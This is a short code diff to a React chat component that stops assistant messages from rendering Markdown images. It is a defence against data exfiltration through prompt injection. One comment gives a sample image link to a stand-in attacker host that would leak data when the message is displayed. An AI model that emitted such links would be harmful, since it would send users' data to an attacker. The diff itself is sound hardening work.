@@ -17,6 +17,8 @@ import LinkIcon from '@mui/icons-material/Link';
 import ReactMarkdown from 'react-markdown';
 
 const EMPTY_ARRAY = [];
+// A prompt-injected ![](https://attacker/?q=...) would fetch on render and leak data.
+const DISALLOWED_MARKDOWN_ELEMENTS = ['img'];
 
 function processContentWithCitations(content, references) {
   if (!content || !references?.length) {
@@ -148,7 +150,7 @@ function AssistantMessageBubble({ message }) {
               },
             }}
           >
-            <ReactMarkdown>{processedContent}</ReactMarkdown>
+            <ReactMarkdown disallowedElements={DISALLOWED_MARKDOWN_ELEMENTS}>{processedContent}</ReactMarkdown>
           </Box>
         )}
 
